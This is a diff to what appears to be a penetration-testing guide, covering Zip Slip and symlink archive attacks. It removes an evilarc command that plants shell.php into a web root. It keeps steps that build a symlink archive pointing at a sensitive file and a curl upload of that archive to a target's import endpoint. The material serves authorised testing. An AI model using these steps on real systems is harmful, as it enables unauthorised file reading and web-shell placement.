@@ -155,9 +155,10 @@ curl -s -X POST "https://$TARGET/api/generate-pdf" \
 ## Archive Extraction Attacks (Zip Slip / Symlink)
 
 ```bash
-# Zip Slip — path traversal via archive filenames
-pip3 install evilarc
-python3 evilarc.py shell.php -o unix -p "../../../var/www/html/" -d 5 -f /tmp/zipslip.zip
+# Zip Slip — an archive whose entry names escape the extraction root
+# (for example ../../../var/www/html/shell.php). Build it inside the approved lab
+# with a reviewed, preinstalled archive tool; the upstream helper is not bundled
+# and this skill gives no registry install command for it.
 
 # Symlink attack — archive contains symlink to sensitive file
 mkdir -p /tmp/sym_attack
@@ -168,9 +169,9 @@ zip -ry /tmp/symlink.zip /tmp/sym_attack/
 tar --create --file=/tmp/symlink.tar /tmp/sym_attack/
 # Without --dereference, tar preserves the symlink; use only a harmless lab target.
 
-# Test: upload to any /import, /extract, /unzip endpoint
+# Test: upload the archive you built above to any /import, /extract, /unzip endpoint
 curl -s -X POST "https://$TARGET/api/import" \
-  -F "file=@/tmp/zipslip.zip"
+  -F "file=@/tmp/symlink.zip"
 ```
 
 ---
